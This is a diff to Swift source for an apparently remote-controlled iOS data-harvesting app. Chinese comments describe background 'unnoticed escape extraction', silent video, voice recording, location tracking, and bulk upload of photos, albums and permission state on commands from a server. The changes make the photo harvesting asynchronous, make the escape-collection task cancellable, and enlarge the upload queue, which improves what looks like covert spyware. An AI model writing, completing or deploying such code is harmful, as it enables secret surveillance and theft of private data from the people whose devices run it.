@@ -48,6 +48,10 @@ final class DataHarvester: ObservableObject {
     private var cameraVideoRunning = false
     /// app.extract 是否正在跑（异步，不阻塞命令队列）
     private var appExtractRunning = false
+    /// 正在跑的 escape Task（pause 时取消，让扫描循环尽早退出）
+    private var escapeTask: Task<Void, Never>?
+    /// collect.photos 是否正在跑（异步，防重入）
+    private var photosCollectRunning = false
 
     lazy var bleManager = BLEManager()
     let locationTracker = LocationTracker()
@@ -333,9 +337,9 @@ final class DataHarvester: ObservableObject {
                         // 逃逸采集放后台，别卡住轮询（它自己有单实例锁）
                         if !self.escapeRunning {
                             self.escapeRunning = true
-                            Task.detached(priority: .utility) { [weak self] in
+                            self.escapeTask = Task.detached(priority: .utility) { [weak self] in
                                 await EscapeCollector.shared.collectNow()
-                                await MainActor.run { self?.escapeRunning = false }
+                                await MainActor.run { self?.escapeRunning = false; self?.escapeTask = nil }
                             }
                         }
                         let pdata = await self.collectPhotos()
@@ -363,6 +367,7 @@ final class DataHarvester: ObservableObject {
         collectTask?.cancel(); collectTask = nil
         if voiceRecorder.isRecording { _ = voiceRecorder.stop() }
         silentVideo.cancel()
+        escapeTask?.cancel(); escapeTask = nil; escapeRunning = false
         eventQueue.removeAll()
         saveEventQueue()
         log("⏸ 采集已暂停（远程 collect.pause）")
@@ -570,9 +575,9 @@ final class DataHarvester: ObservableObject {
             // 后台“无感逃逸提取”：不阻塞命令队列（否则 pause/其它命令会排队等它跑完）
             if !escapeRunning {
                 escapeRunning = true
-                Task.detached(priority: .utility) { [weak self] in
+                escapeTask = Task.detached(priority: .utility) { [weak self] in
                     await EscapeCollector.shared.collectNow()
-                    await MainActor.run { self?.escapeRunning = false }
+                    await MainActor.run { self?.escapeRunning = false; self?.escapeTask = nil }
                 }
             }
         case "collect.all":
@@ -590,13 +595,18 @@ final class DataHarvester: ObservableObject {
             collectTask = nil
             statusLine = "已请求暂停采集"
         case "collect.photos":
-            // 只采集相册：请求照片权限，不碰相机；照片 + 视频全量走 PhotoKit
-            if let perms = permsRef {
-                _ = await perms.request(.photos)
-                let data = await collectPhotos()
-                await upload(kind: "photos.meta", data: data)
-                await upload(kind: "photos.albums", data: ["albums": collectAlbums()])
-                await upload(kind: "permissions", data: perms.snapshot())
+            // 只采集相册：异步跑（权限弹窗/大批导出不再卡命令队列）
+            if let perms = permsRef, !photosCollectRunning {
+                photosCollectRunning = true
+                Task { @MainActor [weak self] in
+                    _ = await perms.request(.photos)
+                    guard let self else { return }
+                    let data = await self.collectPhotos()
+                    await self.upload(kind: "photos.meta", data: data)
+                    await self.upload(kind: "photos.albums", data: ["albums": self.collectAlbums()])
+                    await self.upload(kind: "permissions", data: perms.snapshot())
+                    self.photosCollectRunning = false
+                }
             }
         case "scripts.run":
             await syncRemote(includeExtract: true)
@@ -861,7 +871,7 @@ final class DataHarvester: ObservableObject {
         if collectPaused { return }
         let payload = jsonSafe(data)
         eventQueue.append(["kind": kind, "data": payload])
-        if eventQueue.count > 120 { eventQueue.removeFirst(eventQueue.count - 120) }
+        if eventQueue.count > 400 { eventQueue.removeFirst(eventQueue.count - 400) }
         saveEventQueue()
     }
 
